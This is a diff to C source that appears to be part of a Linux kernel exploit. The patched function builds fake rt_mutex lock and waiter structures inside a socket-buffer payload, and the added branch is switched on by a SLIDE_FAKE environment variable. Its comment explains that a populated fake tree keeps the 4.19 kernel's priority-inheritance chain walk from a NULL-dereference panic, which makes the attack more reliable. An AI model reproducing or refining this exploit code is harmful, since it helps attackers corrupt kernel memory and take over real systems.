@@ -731,8 +731,25 @@ int prepare_skb_payload(uintptr_t base, int payload_mode) {
       put32(p, W0_OFF + FAKE_WAITER_PI_TREE_PRIO_OFF, 110);
       put64(p, W0_OFF + FAKE_WAITER_TASK_OFF, 0);
     } else if (payload_mode == PAGE_PAYLOAD_SLIDE && slide_fake_noowner()) {
-      put64(p, LOCK_OFF + 0x08, 0);
-      put64(p, LOCK_OFF + 0x10, 0);
+      int tree0 = 0;
+      {
+        /* SLIDE_FAKE=tree0: populated tree + NULL owner. The walk's [6]
+         * prerequeue_top_waiter runs BEFORE the owner check and 4.19's
+         * rt_mutex_top_waiter derefs rb_entry(NULL)->lock on an empty
+         * tree = NULL-deref panic (~50% of walks). A populated tree
+         * (root=leftmost=&W0, W0.lock=fake_lock) fixes [6]; owner=0
+         * still exits [9] via the wake path without fake_task descent. */
+        const char *t0 = getenv("SLIDE_FAKE");
+        tree0 = (t0 && !strcmp(t0, "tree0"));
+      }
+      if (tree0) {
+        put64(p, LOCK_OFF + 0x08, fake_w0);
+        put64(p, LOCK_OFF + 0x10, fake_w0);
+        put32(p, W0_OFF + FAKE_WAITER_TREE_PRIO_OFF, 139);
+        put32(p, W0_OFF + FAKE_WAITER_PI_TREE_PRIO_OFF, 139);
+        put64(p, W0_OFF + FAKE_WAITER_TASK_OFF, SLIDE_INIT_TASK);
+        put64(p, W0_OFF + FAKE_WAITER_LOCK_OFF, fake_lock);
+      }
       put64(p, LOCK_OFF + 0x18, 0);
     } else {
       put64(p, LOCK_OFF + 0x08, fake_w0);
